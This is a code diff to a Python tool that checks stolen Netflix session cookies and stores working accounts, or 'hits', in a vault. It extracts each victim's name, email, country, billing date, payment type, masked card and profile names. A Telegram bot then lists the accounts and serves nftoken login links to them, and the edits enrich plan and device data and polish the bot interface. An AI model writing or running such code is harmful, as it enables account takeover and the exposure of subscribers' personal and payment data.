@@ -163,6 +163,22 @@ NFTOKEN_HEADERS = {
 
 SPINNER_FRAMES = ("⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏")
 PULSE_FRAMES = ("✨", "⚡", "🔮", "🎬", "🚀")
+CARD_BANNERS = ("🌟", "💎", "🔥", "👑", "🎬")
+
+BLOCKED_PROFILE_NAMES = {
+    "kids", "profile", "profiles", "account", "membership", "netflix",
+    "default", "browse", "settings", "sign out", "manage profiles", "home",
+    "unknown", "null", "none", "true", "false", "primary", "member",
+}
+
+PLAN_SPECS = {
+    "premium": {"label": "Premium", "devices": 4, "quality": "4K + HDR", "badge": "👑"},
+    "standard_with_ads": {"label": "Standard with Ads", "devices": 2, "quality": "1080p", "badge": "⚡"},
+    "standard": {"label": "Standard", "devices": 2, "quality": "1080p", "badge": "💎"},
+    "basic": {"label": "Basic", "devices": 1, "quality": "720p", "badge": "🎞️"},
+    "mobile": {"label": "Mobile", "devices": 1, "quality": "480p", "badge": "📱"},
+    "free": {"label": "Free", "devices": 0, "quality": "SD", "badge": "🆓"},
+}
 
 IO_LOCK = threading.Lock()
 STATS_LOCK = threading.Lock()
@@ -507,7 +523,7 @@ def extract_archive_if_needed(file_path, work_root):
     return file_path
 
 # ----------------------------------------------------------------------
-# Account Parsing & Netflix Checker
+# Account Parsing, Real Profile Names & Plan/Device Mapping
 # ----------------------------------------------------------------------
 def _match_first(text, patterns):
     for p in patterns:
@@ -520,34 +536,52 @@ def _parse_bool(val):
     s = (decode_val(val) or "").lower()
     return True if s in {"true", "yes", "1", "on"} else (False if s in {"false", "no", "0", "off"} else None)
 
+def _is_valid_profile_name(name):
+    if not name:
+        return False
+    low = name.strip().lower()
+    if low in BLOCKED_PROFILE_NAMES or len(low) < 1 or len(low) > 28:
+        return False
+    if low.startswith(("http", "nfap", "guid", "user_", "profile_")):
+        return False
+    if re.fullmatch(r"[0-9a-fA-F\-]{12,}", low):
+        return False
+    return True
+
 def extract_profiles(text):
     names = []
-    for p in (r'"profileName"\s*:\s*"([^"]+)"', r'"name"\s*:\s*"([^"]+)"'):
-        for found in re.findall(p, text):
-            d = decode_val(found)
-            if d and d not in names and len(d) <= 40:
-                names.append(d)
-    return ", ".join(names[:8]) if names else None
+    seen = set()
 
-def extract_account_info(html_text):
-    hold_raw = _match_first(html_text, [r'"holdStatus"\s*:\s*(true|false)', r'"isUserOnHold"\s*:\s*(true|false)'])
-    hold_bool = _parse_bool(hold_raw)
-    return {
-        "accountOwnerName": _match_first(html_text, [r'"accountOwnerName"\s*:\s*"([^"]+)"', r'"firstName"\s*:\s*"([^"]+)"']),
-        "email": _match_first(html_text, [r'"emailAddress"\s*:\s*"([^"]+)"', r'"email"\s*:\s*"([^"]+)"']),
-        "countryOfSignup": _match_first(html_text, [r'"currentCountry"\s*:\s*"([^"]+)"', r'"countryOfSignup"\s*:\s*"([^"]+)"']),
-        "memberSince": _match_first(html_text, [r'"memberSince"\s*:\s*"([^"]+)"']),
-        "nextBillingDate": _match_first(html_text, [r'"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"T]+)T', r'"nextBillingDate"\s*:\s*"([^"]+)"']),
-        "membershipStatus": _match_first(html_text, [r'"membershipStatus"\s*:\s*"([^"]+)"']),
-        "maxStreams": _match_first(html_text, [r'"maxStreams"\s*:\s*"?([^",}]+)"?']),
-        "localizedPlanName": _match_first(html_text, [r'"localizedPlanName"\s*:\s*"([^"]+)"', r'"planName"\s*:\s*"([^"]+)"']),
-        "planPrice": _match_first(html_text, [r'"formattedPlanPrice"\s*:\s*"([^"]+)"', r'"formattedPrice"\s*:\s*"([^"]+)"']),
-        "paymentMethodType": _match_first(html_text, [r'"paymentMethodType"\s*:\s*"([^"]+)"']),
-        "maskedCard": _match_first(html_text, [r'"maskedCard"\s*:\s*"([^"]+)"']),
-        "videoQuality": _match_first(html_text, [r'"videoQuality"\s*:\s*"([^"]+)"']),
-        "holdStatus": "Yes" if hold_bool else "No",
-        "profilesDisplay": extract_profiles(html_text),
-    }
+    def _add(raw):
+        d = decode_val(raw)
+        if not d or not _is_valid_profile_name(d):
+            return
+        key = d.lower()
+        if key not in seen:
+            seen.add(key)
+            names.append(d)
+
+    # Priority 1: explicit profileName / summary profile objects
+    for p in (
+        r'"profileName"\s*:\s*"([^"]+)"',
+        r'"summary"\s*:\s*\{[^}]{0,260}?"profileName"\s*:\s*"([^"]+)"',
+        r'"userProfile"\s*:\s*\{[^}]{0,260}?"name"\s*:\s*"([^"]+)"',
+        r'"profiles"\s*:\s*\[[^\]]{0,2400}?\]',
+    ):
+        if p.endswith(r"\]"):
+            for block in re.findall(p, text, flags=re.DOTALL):
+                for found in re.findall(r'"(?:profileName|firstName|name)"\s*:\s*"([^"]+)"', block):
+                    _add(found)
+        else:
+            for found in re.findall(p, text):
+                _add(found)
+
+    # Priority 2: fallback firstName only if no profileName found
+    if not names:
+        for found in re.findall(r'"firstName"\s*:\s*"([^"]+)"', text):
+            _add(found)
+
+    return ", ".join(names[:8]) if names else None
 
 def norm_key(s):
     if not s:
@@ -560,10 +594,10 @@ def derive_plan(info, subscribed):
     if not subscribed and not raw:
         return "free", "Free"
     k = norm_key(raw)
+    if ("ad" in k and ("standard" in k or "supported" in k or "with_ads" in k)) or "std_ads" in k:
+        return "standard_with_ads", "Standard with Ads"
     if "premium" in k or "4k" in k or "uhd" in k:
         return "premium", "Premium"
-    if "standard" in k and "ad" in k:
-        return "standard_with_ads", "Standard With Ads"
     if "standard" in k:
         return "standard", "Standard"
     if "basic" in k:
@@ -571,6 +605,48 @@ def derive_plan(info, subscribed):
     if "mobile" in k:
         return "mobile", "Mobile"
     return (k or "unknown"), (raw or "Unknown")
+
+def enrich_plan_metadata(info, subscribed=True):
+    info = dict(info or {})
+    plan_key, plan_label = derive_plan(info, subscribed)
+    spec = PLAN_SPECS.get(plan_key, {"label": plan_label, "devices": 2, "quality": "1080p", "badge": "💎"})
+
+    if not decode_val(info.get("localizedPlanName")):
+        info["localizedPlanName"] = spec["label"]
+
+    raw_streams = decode_val(info.get("maxStreams"))
+    if not raw_streams or not re.search(r"\d", raw_streams):
+        info["maxStreams"] = str(spec["devices"])
+
+    raw_quality = decode_val(info.get("videoQuality"))
+    if not raw_quality or norm_key(raw_quality) in {"unknown", "none", "null"}:
+        info["videoQuality"] = spec["quality"]
+
+    info["planKey"] = plan_key
+    info["planBadge"] = spec["badge"]
+    info["deviceLimitDisplay"] = f"{info['maxStreams']} devices"
+    return info
+
+def extract_account_info(html_text):
+    hold_raw = _match_first(html_text, [r'"holdStatus"\s*:\s*(true|false)', r'"isUserOnHold"\s*:\s*(true|false)'])
+    hold_bool = _parse_bool(hold_raw)
+    raw_info = {
+        "accountOwnerName": _match_first(html_text, [r'"accountOwnerName"\s*:\s*"([^"]+)"', r'"ownerName"\s*:\s*"([^"]+)"']),
+        "email": _match_first(html_text, [r'"emailAddress"\s*:\s*"([^"]+)"', r'"email"\s*:\s*"([^"]+)"']),
+        "countryOfSignup": _match_first(html_text, [r'"currentCountry"\s*:\s*"([^"]+)"', r'"countryOfSignup"\s*:\s*"([^"]+)"']),
+        "memberSince": _match_first(html_text, [r'"memberSince"\s*:\s*"([^"]+)"']),
+        "nextBillingDate": _match_first(html_text, [r'"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"T]+)T', r'"nextBillingDate"\s*:\s*"([^"]+)"']),
+        "membershipStatus": _match_first(html_text, [r'"membershipStatus"\s*:\s*"([^"]+)"']),
+        "maxStreams": _match_first(html_text, [r'"maxStreams"\s*:\s*"?([^",}]+)"?', r'"maxDeviceCount"\s*:\s*"?([^",}]+)"?']),
+        "localizedPlanName": _match_first(html_text, [r'"localizedPlanName"\s*:\s*"([^"]+)"', r'"planName"\s*:\s*"([^"]+)"']),
+        "planPrice": _match_first(html_text, [r'"formattedPlanPrice"\s*:\s*"([^"]+)"', r'"formattedPrice"\s*:\s*"([^"]+)"']),
+        "paymentMethodType": _match_first(html_text, [r'"paymentMethodType"\s*:\s*"([^"]+)"']),
+        "maskedCard": _match_first(html_text, [r'"maskedCard"\s*:\s*"([^"]+)"']),
+        "videoQuality": _match_first(html_text, [r'"videoQuality"\s*:\s*"([^"]+)"', r'"maxVideoQuality"\s*:\s*"([^"]+)"']),
+        "holdStatus": "Yes" if hold_bool else "No",
+        "profilesDisplay": extract_profiles(html_text),
+    }
+    return enrich_plan_metadata(raw_info, subscribed=True)
 
 def is_current_member(info):
     return norm_key((info or {}).get("membershipStatus")) == "current_member"
@@ -794,7 +870,7 @@ def run_random_single_check(target_path, progress_cb=None):
                         "id": hit_id,
                         "cookie_fp": fp,
                         "cookie": netscape,
-                        "info": info,
+                        "info": enrich_plan_metadata(info, subscribed=True),
                         "nftoken": nft,
                         "checked_at": datetime.now(timezone.utc).isoformat(),
                     }
@@ -939,7 +1015,8 @@ def background_hits_rechecker_loop():
                 status, info, nft = check_single_cookie(cookies, proxies)
                 _bump_stat("hits_rechecked")
                 if status == "hit":
-                    rec["info"] = {**(rec.get("info") or {}), **info}
+                    merged = enrich_plan_metadata({**(rec.get("info") or {}), **info}, subscribed=True)
+                    rec["info"] = merged
                     if nft:
                         rec["nftoken"] = nft
                     rec["rechecked_at"] = datetime.now(timezone.utc).isoformat()
@@ -979,7 +1056,7 @@ def build_dashboard_payload():
     for rec in store.values():
         if not isinstance(rec, dict):
             continue
-        info = rec.get("info") or {}
+        info = enrich_plan_metadata(rec.get("info") or {}, subscribed=True)
         country = (decode_val(info.get("countryOfSignup")) or "??").upper()
         _, plan_label = derive_plan(info, True)
         by_country[country] += 1
@@ -1145,7 +1222,7 @@ def tg_api(token, method, payload=None, timeout=35):
         return {"ok": False}
 
 def tg_answer_cb(token, cq_id, text="", show_alert=False):
-    payload = {"callback_query_id": cq_id, "cache_time": 0, "show_alert": show_alert}
+    payload = {"callback_query_id": cq_id, "cache_time": 0, "show_alert": bool(show_alert)}
     if text:
         payload["text"] = text[:190]
     tg_api(token, "answerCallbackQuery", payload, timeout=15)
@@ -1214,19 +1291,22 @@ def tg_send_document_safe(token, chat_id, file_path, caption=""):
         return {"ok": False, "error": str(exc)}
 
 # ----------------------------------------------------------------------
-# Zero-Cache UI Builders (Short, Safe callback_data <= 64 bytes)
+# Rich Animated UI Builders (Short Safe callback_data <= 64 bytes)
 # ----------------------------------------------------------------------
 def _ordered_hit_ids(store=None):
     data = store if store is not None else read_hits_store_fresh()
     return sorted(data.keys())
 
+def _ui_frame():
+    return random.choice(PULSE_FRAMES)
+
 def build_welcome_text(from_obj):
     name = _esc(_user_greeting_name(from_obj))
     dash = build_dashboard_payload()
     stats = dash["stats"]
-    pulse = random.choice(PULSE_FRAMES)
+    pulse = _ui_frame()
     top_countries = ", ".join(f"{x['country']}:{x['count']}" for x in dash["hits_by_country"][:4]) or "None"
-    top_plans = ", ".join(f"{x['plan']}:{x['count']}" for x in dash["hits_by_plan"][:3]) or "None"
+    top_plans = ", ".join(f"{x['plan']}:{x['count']}" for x in dash["hits_by_plan"][:4]) or "None"
     return (
         f"{pulse} <b>Welcome, {name}!</b> {pulse}\n"
         "━━━━━━━━━━━━━━━━━━━━━━\n"
@@ -1235,19 +1315,21 @@ def build_welcome_text(from_obj):
         f"⚡ <b>CPM:</b> <code>{stats['last_cpm']}</code> | <b>Mode:</b> <code>{_esc(stats['mode'])}</code>\n"
         f"🌍 <b>Countries:</b> <code>{_esc(top_countries)}</code>\n"
         f"💎 <b>Plans:</b> <code>{_esc(top_plans)}</code>\n"
-        f"🌐 <b>Dashboard:</b> <code>https://{_esc(FQDN)}</code>\n"
+        f"🌐 <b>Showcase:</b> <code>https://{_esc(FQDN)}</code>\n"
         "━━━━━━━━━━━━━━━━━━━━━━\n"
-        "Tap <b>Accounts</b> below to browse stored hits (10/page)."
+        "✨ Use the rich buttons below for instant pop-ups &amp; 10/page vault."
     )
 
 def build_welcome_kb(user_id):
+    fx = _ui_frame()
     rows = [
         [
-            {"text": "🎬 Accounts (10/page)", "callback_data": "p:0"},
-            {"text": "📊 Dashboard", "callback_data": "dash"},
+            {"text": f"{fx} Vault (10/page)", "callback_data": "p:0"},
+            {"text": "📊 Live Dashboard", "callback_data": "dash"},
         ],
         [
-            {"text": "🔄 Refresh", "callback_data": "home"},
+            {"text": "🔄 Sync & Pop-up", "callback_data": "home"},
+            {"text": "🌐 Open Web UI", "url": f"https://{FQDN}"},
         ],
     ]
     if is_admin(user_id):
@@ -1267,38 +1349,49 @@ def build_hits_kb(hit_ids, page=0, page_size=10):
     rows = []
     for offset, hid in enumerate(chunk):
         idx = start + offset
-        info = (store.get(hid) or {}).get("info") or {}
+        info = enrich_plan_metadata((store.get(hid) or {}).get("info") or {}, subscribed=True)
         country = info.get("countryOfSignup") or "??"
-        _, plan_lbl = derive_plan(info, True)
+        badge = info.get("planBadge") or "💎"
+        plan_lbl = info.get("localizedPlanName") or "Plan"
+        devs = info.get("maxStreams") or "?"
         email = info.get("email") or hid
-        rows.append([{"text": f"{idx + 1}. 🌍 {country} | 💎 {plan_lbl} | {email[:20]}", "callback_data": f"h:{idx}:{page}"}])
+        rows.append([
+            {
+                "text": f"{idx + 1}. 🌍 {country} {badge} {plan_lbl} ({devs}d) · {email[:15]}",
+                "callback_data": f"h:{idx}:{page}",
+            }
+        ])
     nav = []
     if page > 0:
-        nav.append({"text": "⬅️ Previous", "callback_data": f"p:{page - 1}"})
+        nav.append({"text": "⬅️ Prev", "callback_data": f"p:{page - 1}"})
     if start + page_size < total:
         nav.append({"text": "Next ➡️", "callback_data": f"p:{page + 1}"})
     if nav:
         rows.append(nav)
-    rows.append([{"text": "🏠 Home", "callback_data": "home"}])
+    rows.append([
+        {"text": "📊 Dashboard", "callback_data": "dash"},
+        {"text": "🏠 Home", "callback_data": "home"},
+    ])
     return {"inline_keyboard": rows}
 
 def build_account_card(rec, return_page=0):
-    info = (rec or {}).get("info") or {}
-    _, plan_lbl = derive_plan(info, True)
+    info = enrich_plan_metadata((rec or {}).get("info") or {}, subscribed=True)
     nft = (rec or {}).get("nftoken") or {}
     tok = nft.get("token")
+    banner = random.choice(CARD_BANNERS)
+    badge = info.get("planBadge") or "💎"
     lines = [
-        "✨ <b>NETFLIX ACCOUNT DETAILS</b> ✨",
+        f"{banner} <b>NETFLIX ACCOUNT SHOWCASE</b> {banner}",
         "━━━━━━━━━━━━━━━━━━━━━━",
         f"👤 <b>Owner:</b> {_esc(info.get('accountOwnerName') or 'UNKNOWN')}",
         f"📧 <b>Email:</b> <code>{_esc(info.get('email') or 'UNKNOWN')}</code>",
         f"🌍 <b>Country:</b> {_esc(info.get('countryOfSignup') or '??')}",
-        f"💎 <b>Plan:</b> {_esc(plan_lbl)} ({_esc(info.get('planPrice') or 'N/A')})",
+        f"{badge} <b>Plan:</b> {_esc(info.get('localizedPlanName') or 'Unknown')} ({_esc(info.get('planPrice') or 'N/A')})",
+        f"📺 <b>Devices:</b> <code>{_esc(info.get('deviceLimitDisplay') or '2 devices')}</code> | 🎞️ <b>Quality:</b> <code>{_esc(info.get('videoQuality') or '1080p')}</code>",
         f"🗓️ <b>Next Billing:</b> <code>{_esc(info.get('nextBillingDate') or 'UNKNOWN')}</code>",
-        f"🎞️ <b>Quality:</b> {_esc(info.get('videoQuality') or 'UNKNOWN')} | <b>Streams:</b> {_esc(info.get('maxStreams') or '?')}",
         f"💳 <b>Payment:</b> {_esc(info.get('paymentMethodType') or 'N/A')} {_esc(info.get('maskedCard') or '')}",
         f"⏸️ <b>On Hold:</b> {_esc(info.get('holdStatus') or 'No')}",
-        f"🎭 <b>Profiles:</b> {_esc(info.get('profilesDisplay') or 'None')}",
+        f"🎭 <b>Profiles:</b> <code>{_esc(info.get('profilesDisplay') or 'None')}</code>",
     ]
     btns = []
     if tok:
@@ -1310,7 +1403,7 @@ def build_account_card(rec, return_page=0):
             {"text": "📺 TV", "url": f"https://www.netflix.com/tv8?nftoken={tok}"},
         ])
     btns.append([
-        {"text": "⬅️ Back to Accounts", "callback_data": f"p:{return_page}"},
+        {"text": "⬅️ Back", "callback_data": f"p:{return_page}"},
         {"text": "🏠 Home", "callback_data": "home"},
     ])
     return "\n".join(lines), {"inline_keyboard": btns}
@@ -1325,7 +1418,7 @@ def _dashboard_text():
         "━━━━━━━━━━━━━━━━━━━━━━\n"
         f"⏳ Checking: <code>{s['accounts_checking']}</code> | Checked: <code>{s['accounts_checked_total']}</code>\n"
         f"💾 Stored Hits: <code>{d['stored_hits']}</code> | ⚡ CPM: <code>{s['last_cpm']}</code>\n"
-        f"🌐 URL: <code>https://{_esc(FQDN)}</code>\n\n"
+        f"🌐 Showcase: <code>https://{_esc(FQDN)}</code>\n\n"
         f"<b>🌍 Hits by Country</b>\n{c_lines}\n\n"
         f"<b>💎 Hits by Plan</b>\n{p_lines}"
     )
@@ -1372,7 +1465,7 @@ def animate_check_to_inbox(token, chat_id, msg_id, local_path, fname):
             f"• Total: <code>{res['total']}</code> | ⚡ CPM: <code>{res['cpm']}</code>\n"
             f"• ✅ Hits: <code>{res['hits']}</code> | ⏭️ Skip: <code>{res['skipped']}</code> | "
             f"🆓 Free: <code>{res['free']}</code> | ⏸️ Hold: <code>{res['on_hold']}</code> | 💀 Dead: <code>{res['dead']}</code>",
-            reply_markup={"inline_keyboard": [[{"text": "🎬 View Stored Accounts", "callback_data": "p:0"}]]},
+            reply_markup={"inline_keyboard": [[{"text": "🎬 Open Vault", "callback_data": "p:0"}]]},
         )
     finally:
         _cleanup_path(local_path)
@@ -1389,14 +1482,18 @@ def _process_callback_query(token, cq):
     mid = msg.get("message_id")
     data = (cq.get("data") or "").strip()
 
-    tg_answer_cb(token, cq_id)
     if not chat_id or not mid:
+        tg_answer_cb(token, cq_id, "Ready", show_alert=False)
         return
 
     try:
         if data == "home":
+            dash = build_dashboard_payload()
+            tg_answer_cb(token, cq_id, f"✨ Synced! Hits: {dash['stored_hits']} | Checking: {dash['stats']['accounts_checking']}", show_alert=True)
             tg_edit(token, chat_id, mid, build_welcome_text(frm), reply_markup=build_welcome_kb(uid))
         elif data == "dash":
+            dash = build_dashboard_payload()
+            tg_answer_cb(token, cq_id, f"📊 Live Dashboard: {dash['stored_hits']} hits on {FQDN}", show_alert=True)
             tg_edit(token, chat_id, mid, _dashboard_text(), reply_markup=build_welcome_kb(uid))
         elif data.startswith("p:"):
             raw_page = data.split(":", 1)[1]
@@ -1404,10 +1501,12 @@ def _process_callback_query(token, cq):
             store = read_hits_store_fresh()
             ids = _ordered_hit_ids(store)
             if not ids:
+                tg_answer_cb(token, cq_id, "📭 No hits stored in mount yet.", show_alert=True)
                 tg_edit(token, chat_id, mid, "📭 No hits stored in mount yet.", reply_markup=build_welcome_kb(uid))
                 return
             pages = (len(ids) - 1) // 10 + 1
             page = max(0, min(page, pages - 1))
+            tg_answer_cb(token, cq_id, f"🎬 Vault Page {page + 1}/{pages}", show_alert=False)
             tg_edit(
                 token, chat_id, mid,
                 f"🎬 <b>Stored Hits ({len(ids)}) — Page {page + 1}/{pages}</b>",
@@ -1420,26 +1519,35 @@ def _process_callback_query(token, cq):
             store = read_hits_store_fresh()
             ids = _ordered_hit_ids(store)
             if idx < 0 or idx >= len(ids):
-                tg_edit(token, chat_id, mid, "⚠️ Account list changed. Tap Accounts to refresh.", reply_markup=build_welcome_kb(uid))
+                tg_answer_cb(token, cq_id, "⚠️ Account list changed. Refreshing...", show_alert=True)
+                tg_edit(token, chat_id, mid, "⚠️ Account list changed. Tap Vault to refresh.", reply_markup=build_welcome_kb(uid))
                 return
             rec = store.get(ids[idx])
             if not rec:
+                tg_answer_cb(token, cq_id, "⚠️ Account no longer in mount store.", show_alert=True)
                 tg_edit(token, chat_id, mid, "⚠️ Account no longer in mount store.", reply_markup=build_welcome_kb(uid))
                 return
+            info = enrich_plan_metadata((rec or {}).get("info") or {}, subscribed=True)
+            tg_answer_cb(token, cq_id, f"💎 {info.get('localizedPlanName')} · {info.get('deviceLimitDisplay')} · {info.get('countryOfSignup')}", show_alert=True)
             txt, kb = build_account_card(rec, return_page=ret_page)
             tg_edit(token, chat_id, mid, txt, reply_markup=kb)
         elif data == "stats":
             if not is_admin(uid):
-                tg_answer_cb(token, cq_id, "Admin only", show_alert=True)
+                tg_answer_cb(token, cq_id, "⛔ Admin only", show_alert=True)
                 return
+            tg_answer_cb(token, cq_id, "📈 Mount stats loaded", show_alert=False)
             tg_edit(token, chat_id, mid, _stats_text(), reply_markup=build_welcome_kb(uid))
         elif data == "clear":
             if not is_admin(uid):
-                tg_answer_cb(token, cq_id, "Admin only", show_alert=True)
+                tg_answer_cb(token, cq_id, "⛔ Admin only", show_alert=True)
                 return
             write_hits_store_fresh({})
+            tg_answer_cb(token, cq_id, "🧹 Mount hits store cleared!", show_alert=True)
             tg_edit(token, chat_id, mid, "🧹 Mount hits store cleared.", reply_markup=build_welcome_kb(uid))
+        else:
+            tg_answer_cb(token, cq_id, "✨ Done", show_alert=False)
     except Exception:
+        tg_answer_cb(token, cq_id, "⚠️ Action failed temporarily", show_alert=True)
         tg_send(token, chat_id, "⚠️ Action failed temporarily. Try /start or /hits.")
 
 def _process_message(token, msg):
